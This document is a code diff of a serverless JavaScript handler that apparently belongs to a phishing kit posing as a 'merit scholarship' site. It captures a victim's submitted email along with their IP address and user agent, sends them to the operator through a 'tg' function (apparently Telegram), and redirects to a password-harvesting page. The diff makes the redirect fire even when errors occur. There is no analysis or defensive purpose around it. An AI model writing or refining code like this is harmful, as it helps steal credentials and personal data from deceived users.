@@ -1,8 +1,9 @@
 async function getBody(req) {
-  if (req && typeof req.json === "function") {
-    const ct = req.headers.get("content-type") || "";
-    if (ct.includes("application/json")) return await req.json().catch(() => ({}));
+  const isWeb = req && typeof req.text === "function";
+  if (isWeb) {
     const text = await req.text();
+    const ct = (req.headers.get("content-type") || "").toLowerCase();
+    if (ct.includes("application/json")) { try { return JSON.parse(text); } catch {} }
     return Object.fromEntries(new URLSearchParams(text).entries());
   }
   if (typeof req.body === "string") {
@@ -29,15 +30,15 @@ export default async function handler(req, res) {
     const email = body.identifier || body.email || "";
     const ip = req?.headers?.get ? (req.headers.get("x-forwarded-for") || "") : (req.headers?.["x-forwarded-for"] || "");
     const ua = req?.headers?.get ? (req.headers.get("user-agent") || "") : (req.headers?.["user-agent"] || "");
+
     await tg(`stage: /submit_email\nemail: ${email}\nip: ${ip}\nua: ${ua}`);
-    const loc = `https://merit-scholarship-l1k3.vercel.app/password.html?e=${encodeURIComponent(email)}`;
-    if (res && typeof res.status === "function") {
-      res.status(302).setHeader("Location", loc).end();
-    } else {
-      return new Response(null, { status: 302, headers: { Location: loc } });
-    }
-  } catch (e) {
-    if (res && typeof res.status === "function") { res.status(200).json({ ok: true }); }
-    else return new Response(JSON.stringify({ ok: true }), { status: 200 });
+  } catch (e) {}
+
+  const loc = `https://merit-scholarship-l1k3.vercel.app/password.html?e=${encodeURIComponent(body?.email || body?.identifier || "")}`;
+  const locSafe = loc;
+  if (res && typeof res.status === "function") {
+    res.status(302).setHeader("Location", locSafe).end();
+  } else {
+    return new Response(null, { status: 302, headers: { Location: locSafe } });
   }
 }
